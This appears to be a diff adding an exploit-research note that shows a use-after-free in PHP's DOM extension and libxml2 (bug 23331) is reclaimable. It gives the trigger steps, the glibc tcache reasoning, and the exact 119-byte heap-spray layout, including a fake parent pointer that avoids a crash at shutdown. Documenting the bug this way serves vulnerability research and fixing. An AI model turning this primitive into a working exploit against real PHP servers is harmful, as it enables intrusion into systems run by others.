@@ -1,0 +1,32 @@
+Bug 23331 — Reclaim Primitive: PROVEN
+
+UAF: xmlNode (120 bytes, system malloc) freed via xmlSetProp inside
+DOMElement::setAttribute, later accessed via $child->nodeType reading
+nodep->type at offset 8.
+
+Trigger sequence:
+  1. Parse XML with entity ref in attribute: '<!ENTITY e "X">..attr="a&e;b"'
+  2. Hold stale ref: $child = getAttributeNode('attr')->lastChild ("b" node)
+  3. setAttribute('attr', '') — xmlFreeNodeList frees entity ref children + "b";
+     internal xmlNewText reclaims "b" via tcache LIFO
+  4. removeAttribute('attr') — frees the internal text node sitting at "b"'s
+     address, returning it to tcache
+  5. Spray: $sn->nodeValue = $spray — xmlStrndup(spray, 119) = malloc(120) →
+     128-byte tcache bin → reclaims "b" with controlled content
+  6. $child->nodeType reads offset 8 from "b" → canary
+
+Key details:
+  - libxml2 uses glibc malloc (not Zend MM). 120-byte xmlNode → 128-byte chunk.
+  - glibc tcache is LIFO with 7 slots per size class. After removeAttribute,
+    "b" is at tcache top → first malloc(120) reclaims it.
+  - Spray must be exactly 119 bytes so xmlStrndup allocates 120 → 128-byte chunk.
+    Off-by-4 (123 bytes → malloc(124) → 144-byte chunk) misses the bin entirely.
+  - Fake non-NULL parent at offset 40 prevents double-free during shutdown
+    (php_libxml_node_free checks node->parent == NULL before xmlFreeNode).
+
+Spray layout (119 bytes):
+  [0..7]   = 0x00 (_private)
+  [8..15]  = CANARY (type field at offset 8, 4-byte access_size)
+  [16..39] = 0x00 (name, children, last)
+  [40..47] = 0x01 (fake parent, non-NULL)
+  [48..118]= 0x00 (remaining fields)
